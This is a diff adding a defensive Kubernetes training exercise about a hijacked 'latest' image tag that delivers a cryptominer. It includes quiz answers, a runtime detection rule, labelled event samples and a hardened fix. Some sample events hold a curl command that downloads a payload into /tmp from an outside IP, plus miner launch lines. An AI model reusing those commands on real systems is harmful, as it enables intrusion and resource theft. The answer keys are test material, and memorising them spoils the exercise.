@@ -1,0 +1,252 @@
+id: latest-is-not-a-version
+title: Latest is not a version
+difficulty: 3
+summary: The checkout service pulls a community image by its "latest" tag on every start. Someone else now decides what that tag points to.
+attack:
+  - {id: T1525, name: Implant Internal Image}
+  - {id: T1204.003, name: "User Execution: Malicious Image"}
+  - {id: T1496, name: Resource Hijacking}
+briefing: |
+  "checkout" in the payments namespace was built on a community helper image,
+  referenced as community/checkout-helper:latest with imagePullPolicy: Always.
+  It runs as root with a writable filesystem.
+
+  A tag is a movable label. Last night the maintainer's registry account was
+  taken over and "latest" was pointed at a new image: the same application,
+  plus a script that downloads a cryptocurrency miner into /tmp and starts it.
+
+  Nothing in your cluster changed. No manifest was edited and no API call was
+  made. The next time a checkout pod restarted, it pulled the new image.
+manifest: |
+  apiVersion: v1
+  kind: Namespace
+  metadata:
+    name: payments
+  ---
+  apiVersion: apps/v1
+  kind: Deployment
+  metadata:
+    name: checkout
+    namespace: payments
+  spec:
+    replicas: 2
+    selector:
+      matchLabels: {app: checkout}
+    template:
+      metadata:
+        labels: {app: checkout}
+      spec:
+        containers:
+          - name: checkout
+            image: registry.example.net/community/checkout-helper:latest
+            imagePullPolicy: Always
+            ports:
+              - containerPort: 3000
+            securityContext:
+              runAsUser: 0
+recon:
+  intro: This time you are the defender reading the manifest after the fact. Work out how the attacker got in without touching the cluster.
+  questions:
+    - id: tag
+      prompt: Why did the running code change when no manifest did?
+      options:
+        - Kubernetes updates images automatically every night
+        - "The manifest names a tag, and a tag can be re-pointed at a different image by whoever controls the repository"
+        - The Deployment's replica count changed
+        - The node's operating system was patched
+      answer: 1
+      explain: The tag latest (or any tag) is a pointer the registry owner can move. With imagePullPolicy Always, every new pod asks the registry what the tag means right now.
+    - id: pin
+      prompt: Which image reference cannot be changed underneath you?
+      options:
+        - "checkout-helper:latest"
+        - "checkout-helper:stable"
+        - "checkout-helper:2.3"
+        - "checkout-helper@sha256:<digest>"
+      answer: 3
+      explain: A digest is the hash of the image's content. A different image has a different digest, so the reference either resolves to exactly what you reviewed or fails. Version tags are better than latest but are still movable.
+    - id: land
+      prompt: The implant downloads a binary to /tmp and runs it. Which setting would have stopped that step even with the bad image running?
+      options:
+        - More replicas
+        - "A read-only root filesystem, with no writable mount it can execute from"
+        - A larger memory limit
+        - A different namespace name
+      answer: 1
+      explain: Most implants need to write somewhere before they can run their payload. A read-only root filesystem (and running as a non-root user) removes the easy places. It does not replace pinning the image, but it breaks the common second stage.
+detect:
+  log_source: Container runtime events (Falco-style)
+  intro: |
+    The API audit log has nothing: the attack happened in the registry and then
+    inside the container. These are process and network events from a runtime
+    sensor. Write a rule for the checkout containers doing what a web service
+    never does.
+  starter: |
+    title: Unexpected process in a checkout container
+    logsource:
+      product: container
+      service: runtime
+    detection:
+      selection:
+        proc.name:
+          - curl
+          - wget
+      condition: selection
+  hints:
+    - The starter fires on a build job in the ci namespace that uses curl all day, and misses the miner itself. Scope the rule to the checkout workload first.
+    - "Add a selection on k8s.ns.name: payments and k8s.pod.name|startswith: checkout-. Then decide what is abnormal inside that scope."
+    - "A binary executing from /tmp or /dev/shm is the stronger signal: proc.exepath|startswith with both paths. Combine it with the download tools: condition: scope and 1 of sel_*"
+  reference: |
+    title: Unexpected process in a checkout container
+    logsource:
+      product: container
+      service: runtime
+    detection:
+      scope:
+        k8s.ns.name: payments
+        k8s.pod.name|startswith: checkout-
+      sel_download:
+        proc.name:
+          - curl
+          - wget
+      sel_tmp_exec:
+        proc.exepath|startswith:
+          - /tmp/
+          - /dev/shm/
+      condition: scope and 1 of sel_*
+  samples:
+    - id: e1
+      label: benign
+      note: The checkout application starting
+      event:
+        evt: {type: execve}
+        proc: {name: node, exepath: /usr/local/bin/node, cmdline: "node server.js"}
+        user: {name: root}
+        container: {image: {repository: registry.example.net/community/checkout-helper, tag: latest}}
+        k8s: {ns: {name: payments}, pod: {name: checkout-7b6d5f-k9x2m}}
+    - id: e2
+      label: attack
+      note: The implant fetching its payload
+      event:
+        evt: {type: execve}
+        proc: {name: curl, exepath: /usr/bin/curl, cmdline: "curl -fsSL -o /tmp/.cache/kworkerd http://198.51.100.200/k"}
+        user: {name: root}
+        container: {image: {repository: registry.example.net/community/checkout-helper, tag: latest}}
+        k8s: {ns: {name: payments}, pod: {name: checkout-7b6d5f-k9x2m}}
+    - id: e3
+      label: attack
+      note: The miner starting from /tmp
+      event:
+        evt: {type: execve}
+        proc: {name: kworkerd, exepath: /tmp/.cache/kworkerd, cmdline: "/tmp/.cache/kworkerd -o 198.51.100.201:3333 --donate-level 0"}
+        user: {name: root}
+        container: {image: {repository: registry.example.net/community/checkout-helper, tag: latest}}
+        k8s: {ns: {name: payments}, pod: {name: checkout-7b6d5f-k9x2m}}
+    - id: e4
+      label: benign
+      note: A build job in the ci namespace downloading a dependency
+      event:
+        evt: {type: execve}
+        proc: {name: curl, exepath: /usr/bin/curl, cmdline: "curl -fsSLO https://packages.example.org/tool-1.2.tgz"}
+        user: {name: builder}
+        container: {image: {repository: registry.example.net/ci/builder, tag: "2026.11"}}
+        k8s: {ns: {name: ci}, pod: {name: build-48213-x7q}}
+    - id: e5
+      label: benign
+      note: Checkout connecting to its database
+      event:
+        evt: {type: connect}
+        proc: {name: node, exepath: /usr/local/bin/node, cmdline: "node server.js"}
+        fd: {sip: 10.96.14.20, sport: 5432}
+        container: {image: {repository: registry.example.net/community/checkout-helper, tag: latest}}
+        k8s: {ns: {name: payments}, pod: {name: checkout-7b6d5f-k9x2m}}
+    - id: e6
+      label: attack
+      note: A second copy started from shared memory on the other replica
+      event:
+        evt: {type: execve}
+        proc: {name: kworkerd, exepath: /dev/shm/kworkerd, cmdline: "/dev/shm/kworkerd -o 198.51.100.201:3333"}
+        user: {name: root}
+        container: {image: {repository: registry.example.net/community/checkout-helper, tag: latest}}
+        k8s: {ns: {name: payments}, pod: {name: checkout-7b6d5f-p4w8z}}
+    - id: e7
+      label: benign
+      note: A test runner in ci executing a compiled test binary from /tmp
+      event:
+        evt: {type: execve}
+        proc: {name: checkout.test, exepath: /tmp/go-build412/checkout.test, cmdline: "/tmp/go-build412/checkout.test -test.v"}
+        user: {name: builder}
+        container: {image: {repository: registry.example.net/ci/builder, tag: "2026.11"}}
+        k8s: {ns: {name: ci}, pod: {name: test-48214-b2n}}
+    - id: e8
+      label: benign
+      note: The ledger service in payments, which is not checkout, calling its health script
+      event:
+        evt: {type: execve}
+        proc: {name: sh, exepath: /bin/sh, cmdline: "sh /opt/ledger/health.sh"}
+        user: {name: app}
+        container: {image: {repository: registry.example.net/payments/ledger, tag: "8.0.2"}}
+        k8s: {ns: {name: payments}, pod: {name: ledger-5f4c8b-q1w2e}}
+fix:
+  intro: |
+    Make the Deployment run exactly the image you reviewed, and make the
+    container a poor place to land. Use your own registry copy pinned by
+    digest; any sha256 digest of the right shape is accepted here.
+  hints:
+    - "Reference the image as registry.example.net/payments/checkout@sha256:<64 hex characters>. A digest needs no pull policy tricks."
+    - "Run as a non-root user: runAsNonRoot: true and a non-zero runAsUser, replacing runAsUser: 0."
+    - "Add readOnlyRootFilesystem: true, allowPrivilegeEscalation: false and capabilities.drop: [ALL]. If the app needs scratch space, mount an emptyDir at /tmp."
+  checks:
+    - {id: keep, kind: exists, title: Checkout still runs, target: {kind: Deployment, name: checkout, namespace: payments}}
+    - {id: digest, kind: pod, rule: image_by_digest, title: The image is pinned by digest, target: {kind: Deployment, name: checkout}}
+    - {id: non-root, kind: pod, rule: run_as_non_root, title: Does not run as root, target: {kind: Deployment, name: checkout}}
+    - {id: read-only, kind: pod, rule: read_only_root, title: Root filesystem is read-only, target: {kind: Deployment, name: checkout}}
+    - {id: no-escalation, kind: pod, rule: no_privilege_escalation, title: Cannot gain privileges, target: {kind: Deployment, name: checkout}}
+    - {id: drop-caps, kind: pod, rule: drop_all_capabilities, title: Drops all capabilities, target: {kind: Deployment, name: checkout}}
+    - {id: limits, kind: pod, rule: resource_limits, title: Has a memory limit, target: {kind: Deployment, name: checkout}}
+  reference: |
+    apiVersion: v1
+    kind: Namespace
+    metadata:
+      name: payments
+    ---
+    apiVersion: apps/v1
+    kind: Deployment
+    metadata:
+      name: checkout
+      namespace: payments
+    spec:
+      replicas: 2
+      selector:
+        matchLabels: {app: checkout}
+      template:
+        metadata:
+          labels: {app: checkout}
+        spec:
+          automountServiceAccountToken: false
+          containers:
+            - name: checkout
+              image: registry.example.net/payments/checkout@sha256:4f1c0a6d2b8e9c7a5d3f1b0e8c6a4d2f0b9e7c5a3d1f0b8e6c4a2d0f9b7e5c3a
+              ports:
+                - containerPort: 3000
+              resources:
+                limits:
+                  memory: 256Mi
+                  cpu: 500m
+              securityContext:
+                runAsNonRoot: true
+                runAsUser: 10001
+                allowPrivilegeEscalation: false
+                readOnlyRootFilesystem: true
+                capabilities:
+                  drop: ["ALL"]
+debrief: |
+  What went wrong: the cluster trusted a name it did not control. The supply
+  chain is part of the attack surface even when every manifest is reviewed.
+
+  What to carry forward:
+  - Pin images by digest, and copy third-party images into a registry you control before using them.
+  - Admission policy can enforce this: allow only your registry, require digests, verify signatures.
+  - Runtime hardening (non-root, read-only filesystem, no capabilities) will not stop a bad image from running, but it removes the easy second stage.
+  - Resource limits turn a miner from an outage into a throttled nuisance, and the throttling is itself a signal.
+  - Some attacks leave nothing in the API audit log. You need a runtime source as well, or you will not see inside the container.
